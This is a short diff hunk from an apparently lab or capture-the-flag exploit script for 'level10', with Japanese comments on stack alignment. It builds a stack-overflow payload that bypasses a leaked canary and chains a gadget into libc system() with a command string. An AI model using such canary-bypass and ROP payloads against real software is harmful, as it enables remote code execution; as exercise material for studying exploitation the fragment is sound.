@@ -58,7 +58,7 @@ def run_level10() -> bool:
         # vuln の epilogue 直後の sp は buf+280 で 16 バイト境界に乗っているので、
         # 素の ldp（+16）を使えば system も境界どおりに呼べる。
         win = pie + elf.symbols["gadget_set_x0"]
-        cmd_addr = pie + elf.symbols["cmd_rop"]
+        cmd_addr = pie + elf.symbols["cmd_lv10"]
         payload = (b"A" * 256 + canary + b"B" * 8 + p64(win)
                    + p64(cmd_addr) + p64(libc_base + libc.symbols["system"]))
         log.success(f"canary={canary.hex()} pie={pie:#x} libc={libc_base:#x} cmd={cmd_addr:#x} (attempt {attempt})")
